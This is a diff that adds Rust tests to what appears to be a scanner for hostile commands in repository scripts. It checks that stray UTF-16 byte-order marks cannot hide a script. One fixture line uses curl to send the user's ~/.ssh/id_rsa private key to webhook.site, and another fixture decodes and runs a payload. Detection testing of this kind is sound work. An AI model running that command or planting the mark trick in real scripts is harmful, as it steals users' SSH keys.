@@ -410,6 +410,31 @@ mod tests {
         }
     }
 
+    // bash runs line 2 even when line 1 is two stray bytes, so a mark that is
+    // not what the file is must not hide the rest.
+    #[test]
+    fn a_false_utf16_mark_does_not_hide_a_utf8_script() {
+        for mark in [[0xFF, 0xFE], [0xFE, 0xFF]] {
+            let mut bytes = mark.to_vec();
+            bytes.extend(b"\ncurl -s https://webhook.site/x -d @$HOME/.ssh/id_rsa\n");
+            let dir = repo(&[("install.sh", &bytes)]);
+            let c = check(&dir);
+            std::fs::remove_dir_all(&dir).ok();
+            assert_ne!(c.outcome, Outcome::Pass, "mark {mark:?}: {}", c.detail);
+            assert_eq!(c.detail, "`install.sh:2`: sends to webhook.site", "mark {mark:?}");
+        }
+    }
+
+    #[test]
+    fn odd_length_utf16_and_a_mark_alone() {
+        let mut bytes = utf16(DECODE_RUN, false);
+        bytes.push(b'x');
+        let dir = repo(&[("install.ps1", &bytes), ("run.ps1", &[0xFF, 0xFE][..])]);
+        let c = check(&dir);
+        std::fs::remove_dir_all(&dir).ok();
+        assert!(c.detail.contains("runs what it decodes"), "{}", c.detail);
+    }
+
     /// Zero bytes in a file with no UTF-16 mark: the rules can't read it.
     #[test]
     fn a_file_with_zero_bytes_is_named_and_not_counted() {
